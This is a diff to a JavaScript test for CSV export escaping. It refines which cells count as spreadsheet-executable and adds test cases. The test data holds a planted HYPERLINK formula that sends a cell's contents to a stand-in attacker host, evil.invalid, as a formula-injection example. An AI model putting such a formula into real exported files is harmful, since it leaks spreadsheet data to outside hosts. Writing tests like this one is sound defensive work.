@@ -352,10 +352,13 @@ const planted = Object.fromEntries(NUMBER_EXPORT_HEAD.map((head, i) => [head, nu
   did_state: '-2+3',
   monthly_cost: -1.5,
 })[i]]));
-const runnable = (cell) => typeof cell === 'string' && /^[=+\-@\t\r]/.test(cell);
+/* A cell a spreadsheet would run: one that begins with a formula character and
+   is not just a phone number or a signed figure (lib/csv-download.ts). */
+const runnable = (cell) => typeof cell === 'string' && /^[=+\-@\t\r]/.test(cell) && !/^[+-]\d+(\.\d+)?$/.test(cell) && !/^\+\d[\d ]*$/.test(cell);
 is('no exported cell is one a spreadsheet would run', Object.values(planted).filter(runnable), []);
 is('a planted formula in a label is written as text', Object.values(planted).includes(`'=HYPERLINK("https://evil.invalid/?"&A1,"Open")`), true);
-is('the number, which begins with +, is text too', planted[NUMBER_EXPORT_HEAD[0]], "'+12125550100");
+is('the number is written as it is: a + and digits cannot call anything', planted[NUMBER_EXPORT_HEAD[0]], '+12125550100');
+is('a sign followed by more than a number is still made text', planted['State/Region'], "'-2+3");
 is('a real negative figure is left a figure', planted[NUMBER_EXPORT_HEAD[NUMBER_EXPORT_HEAD.length - 1]], -1.5);
 
 console.log(`\nnumber-row-actions: ${passed} passed, ${failed} failed`);
